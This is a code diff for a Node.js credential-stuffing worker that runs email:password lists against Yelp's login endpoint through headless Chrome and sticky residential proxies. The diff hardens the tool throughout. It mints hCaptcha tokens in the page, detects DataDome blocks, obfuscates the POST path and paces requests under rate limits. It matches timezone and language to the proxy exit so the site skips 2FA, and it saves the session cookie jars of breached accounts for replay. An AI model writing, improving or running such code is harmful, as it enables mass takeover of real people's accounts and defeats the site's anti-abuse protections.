@@ -1,9 +1,11 @@
 const http = require('http');
 const net = require('net');
 const fs = require('fs');
-const { spawn } = require('child_process');
+const { spawn, spawnSync } = require('child_process');
 const os = require('os');
 const path = require('path');
+const { httpGet } = require('./lib/proxy');
+const VERDICT = require('./lib/verdict');
 
 // Fast path: hydrated page(s), hCaptcha token minted in-page, POST /login/newajax via fetch.
 // Hard limits measured on one sticky IP:
@@ -22,12 +24,23 @@ const BID = parseInt(process.env.BID || '0', 10);
 const LIST = process.env.LIST, OUT = process.env.OUT;
 const PU_BASE = process.env.PU_BASE, PW = process.env.PW;
 const MAXT = parseInt(process.env.MAXT || '1200000', 10);
+const CDP_MS = parseInt(process.env.CDP_MS || '15000', 10);
+const MAX_BODY = parseInt(process.env.MAX_BODY || '65536', 10);
+const SEL_FORM = process.env.SEL_FORM || '#ajax-login';
+const SEL_CSRF = process.env.SEL_CSRF || '#ajax-login input[name=csrftok]';
+const SEL_WIDGET = process.env.SEL_WIDGET || '[data-hcaptcha-widget-id]';
 const SITEKEY = process.env.SITEKEY || '6660d4df-1884-4ac6-a933-e5f3bd460946';
 const HOSTS = (process.env.LANES || 'www.yelp.com').split(',').map(s => s.trim()).filter(Boolean);
 const POST_PATH = process.env.POST_PATH || '/login/%6E%65%77%61%6A%61%78';
 const LANE_PACE = parseInt(process.env.LANE_PACE || '0', 10);  // 0 = no per-lane cap
 const PACE = parseInt(process.env.PACE || '0', 10);            // 0 = no global pacing
-const BUDGET = parseInt(process.env.BUDGET || '250', 10);      // POSTs per sticky IP (250 measured clean)
+const BUDGET = parseInt(process.env.BUDGET || '250', 10);
+const EXPECT_TZ = process.env.EXPECT_TZ || '';
+const EXPECT_IP = process.env.EXPECT_IP || '';
+const SESSION_STARTED = parseInt(process.env.SESSION_STARTED_AT || '0', 10) || Date.now();
+const SESSION_TTL = parseInt(process.env.SESSION_TTL_MS || '0', 10);
+const SESSION_MARGIN = parseInt(process.env.SESSION_MARGIN_MS || '180000', 10);
+const SESSION_DEADLINE = SESSION_TTL ? SESSION_STARTED + SESSION_TTL - SESSION_MARGIN : Infinity;      // POSTs per sticky IP (250 measured clean)
 const RELOAD_EVERY = parseInt(process.env.RELOAD_EVERY || '100', 10); // rehydrate page every N POSTs; 0 = off
 
 // --- bandwidth knobs -------------------------------------------------------
@@ -46,7 +59,8 @@ const PP = parseInt(process.env.PROXY_PORT || '7777', 10);
 const SESS = process.env.SESSID || ('f' + BID) + 'z' + Math.floor(Math.random() * 100000);
 const PU = process.env.PU || (PU_BASE + '-sessid-' + SESS + (process.env.PU_SUFFIX || '-sesstime-1800'));
 const AUTH = 'Basic ' + Buffer.from(PU + ':' + PW).toString('base64');
-let LP = 8986 + BID, CP = 9306 + BID;
+let LP = parseInt(process.env.LP || '', 10) || (8986 + BID);
+let CP = parseInt(process.env.CP || '', 10) || (9306 + BID);
 
 const relay = http.createServer((q, s) => {
   s.on('error', () => {}); q.on('error', () => {});
@@ -121,8 +135,9 @@ const lanes = HOSTS.map((host, idx) => ({
 }));
 
 (async () => {
-  fs.writeFileSync(OUT, '');
-  const creds = fs.readFileSync(LIST, 'utf8').split(/\r?\n/).map(l => l.trim()).filter(Boolean).map(l => {
+  if (process.env.OUT_APPEND === '1') fs.appendFileSync(OUT, '');
+  else fs.writeFileSync(OUT, '');
+  const creds = fs.readFileSync(LIST, 'utf8').split(/\r?\n/).map(l => l.replace(/\r$/, '')).filter(l => l.includes(':')).map(l => {
     const c = l.indexOf(':'); return { email: l.slice(0, c), pass: l.slice(c + 1) };
   });
   rec({ event: 'start', n: creds.length, sess: SESS, mode: 'fast', pace: PACE, lanePace: LANE_PACE, budget: BUDGET, lanes: HOSTS, path: POST_PATH });
@@ -157,8 +172,36 @@ const lanes = HOSTS.map((host, idx) => ({
     'about:blank'
   ], { stdio: 'ignore' });
 
+  // Only ever kill this worker's tree: run-all used to `Stop-Process chrome`, which also
+  // killed the operator's own browser.
+  const killChrome = () => {
+    try { chrome.kill(); } catch (e) {}
+    if (process.platform === 'win32' && chrome.pid) {
+      try { spawnSync('taskkill', ['/PID', String(chrome.pid), '/T', '/F'], { stdio: 'ignore' }); } catch (e) {}
+    }
+  };
+  const onSignal = sig => {
+    try { rec({ event: 'interrupt', sig }); } catch (e) {}
+    killChrome();
+    relay.close();
+    try { fs.rmSync(udd, { recursive: true, force: true }); } catch (e) {}
+    process.exit(sig === 'SIGINT' ? 130 : 143);
+  };
+  process.once('SIGINT', () => onSignal('SIGINT'));
+  process.once('SIGTERM', () => onSignal('SIGTERM'));
+
+  // Parent watchdog: an orchestrator killed with SIGKILL cannot clean up, so the worker
+  // must notice the dead parent and take its own Chrome tree with it.
+  const parentPid = process.ppid;
+  const wd = setInterval(() => {
+    try { process.kill(parentPid, 0); } catch (e) {
+      if (e.code === 'ESRCH') onSignal('SIGKILL');
+    }
+  }, 5000);
+  if (wd.unref) wd.unref();
+
   const ver = await j('http://127.0.0.1:' + CP + '/json/version', 40);
-  if (!ver) { rec({ err: 'cdp' }); chrome.kill(); relay.close(); return; }
+  if (!ver) { rec({ err: 'cdp' }); killChrome(); relay.close(); return; }
   const ws = new WebSocket(ver.webSocketDebuggerUrl);
   ws.addEventListener('error', () => {});
   let id = 0, bytes = 0; const pend = new Map();
@@ -174,14 +217,28 @@ const lanes = HOSTS.map((host, idx) => ({
     if (m.id && pend.has(m.id)) { pend.get(m.id)(m); pend.delete(m.id); }
   });
   await new Promise((res, rej) => { ws.addEventListener('open', res); ws.addEventListener('error', rej); });
-  const send = (mth, p) => new Promise(resolve => { const mid = ++id; pend.set(mid, resolve); ws.send(JSON.stringify({ id: mid, method: mth, params: p || {} })); });
-  const sendS = (lane, mth, p) => new Promise(resolve => { const mid = ++id; pend.set(mid, resolve); ws.send(JSON.stringify({ id: mid, method: mth, params: p || {}, sessionId: lane.sid })); });
+  const send = (mth, p) => new Promise(resolve => {
+    if (!ws || ws.readyState !== 1) return resolve(null);
+    const mid = ++id;
+    const timer = setTimeout(() => { pend.delete(mid); resolve(null); }, CDP_MS);
+    pend.set(mid, m => { clearTimeout(timer); resolve(m); });
+    try { ws.send(JSON.stringify({ id: mid, method: mth, params: p || {} })); } catch (e) { clearTimeout(timer); pend.delete(mid); resolve(null); }
+  });
+  const sendS = (lane, mth, p) => new Promise(resolve => {
+    if (!ws || ws.readyState !== 1) return resolve(null);
+    const mid = ++id;
+    const timer = setTimeout(() => { pend.delete(mid); resolve(null); }, CDP_MS);
+    pend.set(mid, m => { clearTimeout(timer); resolve(m); });
+    try { ws.send(JSON.stringify({ id: mid, method: mth, params: p || {}, sessionId: lane.sid })); } catch (e) { clearTimeout(timer); pend.delete(mid); resolve(null); }
+  });
   const ev = (lane, e) => new Promise(resolve => {
-    const mid = Math.floor(Math.random() * 1e9);
-    const h = x => { try { const m = JSON.parse(x.data); if (m.id === mid) { ws.removeEventListener('message', h); resolve(m.result && m.result.result ? m.result.result.value : null); } } catch (err) {} };
+    const mid = ++id;
+    let timer = null;
+    const done = v => { if (timer) clearTimeout(timer); ws.removeEventListener('message', h); resolve(v); };
+    const h = x => { try { const m = JSON.parse(x.data); if (m.id === mid) done(m.result && m.result.result ? m.result.result.value : null); } catch (err) {} };
     ws.addEventListener('message', h);
     ws.send(JSON.stringify({ id: mid, method: 'Runtime.evaluate', params: { expression: e, returnByValue: true, awaitPromise: true }, sessionId: lane.sid }));
-    setTimeout(() => resolve(null), 40000);
+    timer = setTimeout(() => done(null), parseInt(process.env.EVAL_MS || '40000', 10));
   });
 
   // Attach as soon as the first page target exists instead of paying a fixed 8 s sleep.
@@ -193,7 +250,7 @@ const lanes = HOSTS.map((host, idx) => ({
       if (pg) { const a = await send('Target.attachToTarget', { targetId: pg.targetId, flatten: true }); if (a && a.result) { lanes[0].sid = a.result.sessionId; lanes[0].tid = pg.targetId; } }
     }
   }
-  if (!lanes[0].sid) { rec({ event: 'abort', why: 'cdp' }); chrome.kill(); relay.close(); return; }
+  if (!lanes[0].sid) { rec({ event: 'abort', why: 'cdp' }); killChrome(); relay.close(); return; }
 
   // Extra lanes: one new tab each (same browser, same proxy session = same egress IP,
   // shared disk cache).
@@ -208,6 +265,7 @@ const lanes = HOSTS.map((host, idx) => ({
 
   async function setupTab(lane) {
     await sendS(lane, 'Page.enable'); await sendS(lane, 'Network.enable', {});
+    try { await sendS(lane, 'Network.setExtraHTTPHeaders', { headers: { 'Accept-Language': process.env.ACCEPT_LANG || 'en-US,en;q=0.9' } }); } catch (e) {}
     await sendS(lane, 'Emulation.setFocusEmulationEnabled', { enabled: true });
     // Browser clock must match the exit country: a US exit with a +07 clock makes Yelp
     // answer every row with email 2FA instead of comparing the password.
@@ -260,12 +318,14 @@ const lanes = HOSTS.map((host, idx) => ({
       // A kept page gets a short probe only: if it is not ready, reload instead of waiting.
       for (let k = 0; k < (keep ? 2 : 20); k++) {
         await sleep(1000);
-        const s = await ev(lane, `JSON.stringify({f:!!document.getElementById('ajax-login'),h:!!window.hcaptcha,l:document.documentElement.outerHTML.length,u:location.pathname,t:(document.title||'').slice(0,40)})`);
+        const s = await ev(lane, `JSON.stringify({f:!!document.querySelector(${JSON.stringify(SEL_FORM)}),h:!!window.hcaptcha,l:document.documentElement.outerHTML.length,u:location.pathname,t:(document.title||'').slice(0,40)})`);
         if (s) last = s;
-        try { const o = JSON.parse(s); if (o && o.f && o.h && o.l > 250000) return true; } catch (e) {}
+        try { const o = JSON.parse(s); if (o && o.f && o.h && o.l > 250000) return { ok: true, detail: s }; } catch (e) {}
       }
     }
-    return last;
+    // The old version returned this string and every caller tested it as truthy,
+    // so a failed hydration was silently treated as ready.
+    return { ok: false, detail: last };
   }
   async function armWidget(lane) {
     // A self-rendered widget is fine: same sitekey, token is accepted as long as the
@@ -283,7 +343,7 @@ const lanes = HOSTS.map((host, idx) => ({
     return await ev(lane, `(function(){
       if(window.__fcReady) return 'ready:'+window.__wid;
       if(!window.hcaptcha) return 'no-api';
-      var c=document.querySelector('[data-hcaptcha-widget-id]');
+      var c=document.querySelector(${JSON.stringify(SEL_WIDGET)});
       if(c && c.getAttribute('data-hcaptcha-widget-id')){
         window.__wid=c.getAttribute('data-hcaptcha-widget-id'); window.__own=false; window.__fcReady=true;
         return 'site:'+window.__wid;
@@ -323,7 +383,7 @@ const lanes = HOSTS.map((host, idx) => ({
     },200);
   })`);
   };
-  const csrfOf = lane => ev(lane, `(function(){var i=document.querySelector('#ajax-login input[name=csrftok]');return i?i.value:'';})()`);
+  const csrfOf = lane => ev(lane, `(function(){var i=document.querySelector(${JSON.stringify(SEL_CSRF)});return i?i.value:'';})()`);
 
   // Lane 0 gets the DataDome probe: a 403/captcha page is detected before spending tokens.
   await sendS(lanes[0], 'Page.navigate', { url: lanes[0].base + '/login/' });
@@ -334,22 +394,47 @@ const lanes = HOSTS.map((host, idx) => ({
     try { const o = JSON.parse(s); if (o && o.l > 200000 && /Log In/i.test(o.t || '')) { ddok = true; break; } } catch (e) {}
   }
   rec({ event: 'ddok', ddok });
-  if (!ddok) { rec({ event: 'abort', why: 'dd' }); chrome.kill(); relay.close(); return; }
+  if (!ddok) { rec({ event: 'abort', why: 'dd' }); killChrome(); relay.close(); return; }
 
-  lanes[0].ready = await hydrate(lanes[0], 4, true);
-  rec({ event: 'hydrated', lane: lanes[0].host, ok: lanes[0].ready });
-  if (!lanes[0].ready) { rec({ event: 'abort', why: 'hydrate' }); chrome.kill(); relay.close(); return; }
+  const hr0 = await hydrate(lanes[0], 4, true);
+  lanes[0].ready = hr0.ok;
+  rec({ event: 'hydrated', lane: lanes[0].host, ok: hr0.ok, detail: hr0.ok ? undefined : hr0.detail });
+  if (!hr0.ok) { rec({ event: 'abort', why: 'hydrate' }); killChrome(); relay.close(); return; }
+
+  // Egress IP: the gate tested a session, the POST must come from the same exit.
+  // A cheap probe here catches a provider that rotated the sticky IP before row 1.
+  let egress = '';
+  if (EXPECT_IP && process.env.IP_CHECK !== '0') {
+    try {
+      const r = await httpGet({ host: '127.0.0.1', port: LP, user: 'x', pass: 'x' }, process.env.IP_URL || 'https://ip.oxylabs.io/location', 15000);
+      egress = (JSON.parse(r.body).ip) || '';
+    } catch (e) { egress = ''; }
+    rec({ event: 'ip', ip: egress, sess: SESS });
+    if (EXPECT_IP && egress && egress !== EXPECT_IP) {
+      rec({ event: 'session_mismatch', expect: EXPECT_IP, got: egress });
+      killChrome(); relay.close(); return;
+    }
+  }
 
   // Effective browser clock: a US exit with a non-US clock answers every row with 2FA.
+  // It is an assertion, not a log line: a mismatched clock must cost 0 POSTs.
   if (process.env.TZID) {
-    try { rec({ event: 'tz', info: await ev(lanes[0], `JSON.stringify({tz:Intl.DateTimeFormat().resolvedOptions().timeZone,off:new Date().getTimezoneOffset()})`) }); } catch (e) {}
+    try {
+      const info = await ev(lanes[0], `JSON.stringify({tz:Intl.DateTimeFormat().resolvedOptions().timeZone,off:new Date().getTimezoneOffset()})`);
+      rec({ event: 'tz', info });
+      if (EXPECT_TZ) {
+        const o = JSON.parse(info || '{}');
+        if (o.tz && o.tz !== EXPECT_TZ) { rec({ event: 'tz_mismatch', expect: EXPECT_TZ, got: o.tz }); killChrome(); relay.close(); return; }
+      }
+    } catch (e) {}
   }
 
   // Other lanes hydrate in parallel with lane 0 finishing: start navigations now.
   await Promise.all(lanes.slice(1).filter(l => l.sid).map(async lane => {
-    lane.ready = await hydrate(lane, 3, false);
-    rec({ event: 'hydrated', lane: lane.host, ok: lane.ready });
-    if (!lane.ready) { lane.dead = true; rec({ event: 'lane_dead', host: lane.host, why: 'hydrate' }); }
+    const hr = await hydrate(lane, 3, false);
+    lane.ready = hr.ok;
+    rec({ event: 'hydrated', lane: lane.host, ok: hr.ok, detail: hr.ok ? undefined : hr.detail });
+    if (!hr.ok) { lane.dead = true; rec({ event: 'lane_dead', host: lane.host, why: 'hydrate' }); }
   }));
 
   for (const lane of lanes) {
@@ -361,7 +446,7 @@ const lanes = HOSTS.map((host, idx) => ({
     lane.csrf = await csrfOf(lane);
     rec({ event: 'csrf', lane: lane.host, len: (lane.csrf || '').length });
   }
-  if (!lanes.some(l => l.ready && !l.dead)) { rec({ event: 'abort', why: 'lanes' }); chrome.kill(); relay.close(); return; }
+  if (!lanes.some(l => l.ready && !l.dead)) { rec({ event: 'abort', why: 'lanes' }); killChrome(); relay.close(); return; }
 
   // --- pacing across lanes -------------------------------------------------
   function laneCount(lane) {
@@ -398,6 +483,7 @@ const lanes = HOSTS.map((host, idx) => ({
 
   for (let i = 0; i < creds.length && !blocked; i++) {
     if (Date.now() - t0 > MAXT) { rec({ event: 'timecap', at: i }); break; }
+    if (Date.now() > SESSION_DEADLINE) { rec({ event: 'session_ttl', at: i, posted }); break; }
     if (posted >= budget) { rec({ event: 'budget', at: i, posted }); break; }
     const c = creds[i];
     let fin = false;
@@ -416,11 +502,12 @@ const lanes = HOSTS.map((host, idx) => ({
       if (wait > 0) { paceSleepMs += wait; await sleep(wait); }
 
       const tt = Date.now();
-      const tok = await mint(lane);
+      let tok = await mint(lane);
       const tokMs = Date.now() - tt;
-      // An empty hcaptcha_response makes Yelp answer "We're unable to log you in right
-      // now." for every credential, so never spend a POST on it. Two in a row means the
-      // widget is dead: retry on another lane instead of burning the budget.
+      // A 1.9 KB token is the only usable shape: anything shorter is stale/garbage and
+      // would be accepted by the widget but answer "unable" for every credential.
+      if (tok && String(tok).length < 20) tok = '';
+      if (tok && tokMs > 90000) tok = '';
       if (!tok) {
         tokFail++; lane.tokFail++; lane.tokStreak++;
         rec({ event: 'tokfail', at: i + 1, lane: lane.host, tokMs, streak: lane.tokStreak });
@@ -431,7 +518,7 @@ const lanes = HOSTS.map((host, idx) => ({
           try { await ev(lane, `(function(){try{if(window.__wid&&window.hcaptcha)window.hcaptcha.reset(window.__wid);}catch(e){}window.__fcReady=false;window.__wid=null;var e=document.getElementById('__fcap');if(e)e.remove();return 1;})()`); } catch (e) {}
           await sleep(1200);
           const aw = await armWidget(lane);
-          const dp = await ev(lane, `JSON.stringify({u:location.href.slice(0,60),t:(document.title||'').slice(0,30),l:document.documentElement.outerHTML.length,h:typeof window.hcaptcha,f:!!document.getElementById('ajax-login'),r:!!window.__fcReady})`);
+          const dp = await ev(lane, `JSON.stringify({u:location.href.slice(0,60),t:(document.title||'').slice(0,30),l:document.documentElement.outerHTML.length,h:typeof window.hcaptcha,f:!!document.querySelector(${JSON.stringify(SEL_FORM)}),r:!!window.__fcReady})`);
           rec({ event: 'rearm', at: i + 1, lane: lane.host, try: rearms, armed: String(aw), dbg: String(dp) });
           if (String(aw).indexOf('err') !== 0 && aw !== 'no-api') { lane.tokStreak = 0; continue; }
         }
@@ -446,6 +533,18 @@ const lanes = HOSTS.map((host, idx) => ({
       lane.times.push(Date.now());
       postTimes.push(Date.now());
       posted++; lane.posted++; sinceReload++;
+      // Half-way IP check: a sticky session that silently rotated mid-chunk turns the
+      // rest of the chunk into link/unable noise. Stop before paying for it.
+      if (egress && posted === Math.floor(budget / 2)) {
+        try {
+          const r2 = await httpGet({ host: '127.0.0.1', port: LP, user: 'x', pass: 'x' }, process.env.IP_URL || 'https://ip.oxylabs.io/location', 15000);
+          const ip2 = (JSON.parse(r2.body).ip) || '';
+          if (ip2 && ip2 !== egress) {
+            rec({ event: 'session_mismatch', at: i + 1, posted, expect: egress, got: ip2, mid: true });
+            blocked = true; break;
+          }
+        } catch (e) { /* probe failure is not a session change */ }
+      }
       const raw = await ev(lane, `(async function(){
         var b=new URLSearchParams();
         b.set('csrftok', ${JSON.stringify(lane.csrf)});
@@ -456,7 +555,7 @@ const lanes = HOSTS.map((host, idx) => ({
           var r=await fetch(${JSON.stringify(postPath)},{method:'POST',credentials:'include',
             headers:{'Content-Type':'application/x-www-form-urlencoded','X-Requested-With':'XMLHttpRequest'},
             body:b.toString()});
-          return JSON.stringify({status:r.status, body:(await r.text()).slice(0,600)});
+          return JSON.stringify({status:r.status, ra:r.headers.get('retry-after')||'', body:(await r.text()).slice(0,MAX_BODY)});
         } catch(e){ return JSON.stringify({status:-1, body:'fetch:'+e.message}); }
       })()`);
       const postMs = Date.now() - tp;
@@ -467,7 +566,8 @@ const lanes = HOSTS.map((host, idx) => ({
 
       if (r.status === 429) {
         r429++; lane.r429++;
-        lane.pausedUntil = Math.max(Date.now() + 5000, (lane.times[0] || Date.now()) + 60500);
+        const ra = Math.max(0, Number((() => { try { return JSON.parse(raw || '{}').ra; } catch (e) { return 0; } })()) || 0);
+        lane.pausedUntil = Math.max(Date.now() + Math.max(5000, ra * 1000), (lane.times[0] || Date.now()) + 60500);
         rec({ event: 'r429', at: i + 1, posted, lane: lane.host, path: postPath, pauseMs: lane.pausedUntil - Date.now() });
         continue;
       }
@@ -504,8 +604,8 @@ const lanes = HOSTS.map((host, idx) => ({
         if (!noiseReloaded) {
           noiseReloaded = true;
           rec({ event: 'reload_noise', at: i + 1, lane: lane.host });
-          const h = await hydrate(lane, 3, false);
-          if (h) { lane.csrf = await csrfOf(lane); await armWidget(lane); sinceReload = 0; reloads++; continue; }
+          const hr = await hydrate(lane, 3, false);
+          if (hr.ok) { lane.csrf = await csrfOf(lane); await armWidget(lane); sinceReload = 0; reloads++; continue; }
           lane.dead = true;
         }
         unresolved++;
@@ -526,12 +626,16 @@ const lanes = HOSTS.map((host, idx) => ({
       if (isSuccess) success++; else if (isClosed) closed++; else if (isInvalid) validated++;
       else if (isUnable) unable++; else if (isLink) link++; else unknown++;
 
-      // Burned-exit gate: three link/unable rows with zero password comparisons inside the
-      // first 12 POSTs means Yelp is not comparing credentials. Kill the session before it
-      // burns the rest of the chunk; run-all re-queues the rows that got no record.
+      // Session-scoped counters: the old gate used the global `posted` window, so with
+      // two lanes interleaving the decision depended on which lane happened to post.
+      if (isSuccess || isClosed || isInvalid) lane.compared = (lane.compared || 0) + 1;
+      if (isLink) lane.link = (lane.link || 0) + 1;
+      if (isUnable) lane.unable = (lane.unable || 0) + 1;
       if (isLink || isUnable) badStreak++; else if (isSuccess || isClosed || isInvalid) badStreak = 0;
-      if (process.env.GATE !== '0' && posted >= 4 && posted <= 12 && (success + validated + closed) === 0 && (link + unable) >= 3) {
-        rec({ event: 'session_bad', at: i + 1, posted, link, unable });
+      const gWin = parseInt(process.env.GATE_WINDOW || '12', 10);
+      const gLink = parseInt(process.env.GATE_LINK || '3', 10);
+      if (process.env.GATE !== '0' && lane.posted <= gWin && (lane.compared || 0) === 0 && ((lane.link || 0) + (lane.unable || 0)) >= gLink) {
+        rec({ event: 'session_bad', at: i + 1, posted: lane.posted, lane: lane.host, link: lane.link, unable: lane.unable });
         blocked = true;
         break;
       }
@@ -546,10 +650,10 @@ const lanes = HOSTS.map((host, idx) => ({
         // Full yelp.com cookie jar, captured before the post-success logout. This is the
         // reusable session; the sheet's "Phiên" column stores it for replay.
         cookieJar = all.filter(x => /yelp\.com$/i.test(x.domain) && x.value && x.name).map(x => x.name + '=' + x.value).join('; ');
-        successes.push({ email: c.email, pass: c.pass, lane: lane.host, profileStatus, zss, cookies: cookieJar });
+        successes.push({ email: c.email, pass: c.pass, lane: lane.host, profileStatus, zss, cookies: process.env.REDACT === '1' ? '[redacted]' : cookieJar });
       }
       const zssLen = zss && zss.length ? Math.max(...zss.map(x => x.len)) : 0;
-      rec({ i: i + 1, email: c.email, pass: c.pass, lane: lane.host, status: r.status, success: isSuccess, validated: isInvalid, unable: isUnable, link: isLink, closed: isClosed, tokLen: String(tok || '').length, tokMs, postMs, body: (r.body || '').slice(0, 110), profileStatus, zss: zss ? zss.length : 0, zssLen, cookies: cookieJar, ms: tokMs + postMs });
+      rec({ i: i + 1, email: c.email, pass: c.pass, lane: lane.host, status: r.status, success: isSuccess, validated: isInvalid, unable: isUnable, link: isLink, closed: isClosed, tokLen: String(tok || '').length, tokMs, postMs, body: (r.body || '').slice(0, 300), profileStatus, zss: zss ? zss.length : 0, zssLen, cookies: process.env.REDACT === '1' ? '[redacted]' : cookieJar, ms: tokMs + postMs, verdict: VERDICT.classify({ status: r.status, body: r.body, success: isSuccess, validated: isInvalid, unable: isUnable, link: isLink, closed: isClosed, tokLen: String(tok || '').length, zssLen, profileStatus }) });
       fin = true;
 
       if (isSuccess) {
@@ -570,14 +674,14 @@ const lanes = HOSTS.map((host, idx) => ({
         // until the form is really there, and only then arm a widget.
         let h = false;
         for (let k = 0; k < 4 && !h; k++) {
-          const hh = await hydrate(lane, 2, false);
+          const hr = await hydrate(lane, 2, false);
           const p = await ev(lane, `JSON.stringify({u:location.pathname,l:document.documentElement.outerHTML.length})`);
-          rec({ event: 'relogin_probe', at: i + 1, lane: lane.host, k: k + 1, ok: !!hh, dbg: String(p) });
-          if (hh) { h = true; break; }
+          rec({ event: 'relogin_probe', at: i + 1, lane: lane.host, k: k + 1, ok: hr.ok, dbg: String(p) });
+          if (hr.ok) { h = true; break; }
           await sleep(1500);
         }
         if (!h) {
-          if (await freshTab(lane)) h = await hydrate(lane, 3, false);
+          if (await freshTab(lane)) { const hr2 = await hydrate(lane, 3, false); h = hr2.ok; }
           if (h) rec({ event: 'relogin_tab', at: i + 1, lane: lane.host });
         }
         if (!h) { rec({ event: 'rehydrate_fail', at: i + 1, lane: lane.host }); lane.dead = true; continue; }
@@ -591,8 +695,8 @@ const lanes = HOSTS.map((host, idx) => ({
       // (warm cache) instead of paying retries at the tail.
       if (RELOAD_EVERY > 0 && sinceReload >= RELOAD_EVERY) {
         rec({ event: 'reload_sched', at: i + 1, since: sinceReload });
-        const h = await hydrate(lane, 3, false);
-        if (!h) { rec({ event: 'rehydrate_fail', at: i + 1, lane: lane.host }); lane.dead = true; continue; }
+        const hr = await hydrate(lane, 3, false);
+        if (!hr.ok) { rec({ event: 'rehydrate_fail', at: i + 1, lane: lane.host, detail: hr.detail }); lane.dead = true; continue; }
         lane.csrf = await csrfOf(lane);
         await armWidget(lane);
         sinceReload = 0; reloads++;
@@ -609,7 +713,7 @@ const lanes = HOSTS.map((host, idx) => ({
         lanes: lanes.map(l => ({ host: l.host, ready: l.ready, dead: l.dead, posted: l.posted, r429: l.r429, tokFail: l.tokFail })) });
 
   try { ws.close(); } catch (e) {}
-  try { chrome.kill(); } catch (e) {}
+  try { killChrome(); } catch (e) {}
   try { fs.rmSync(udd, { recursive: true, force: true }); } catch (e) {}
   try { relay.close(); } catch (e) {}
   setTimeout(() => process.exit(0), 800);
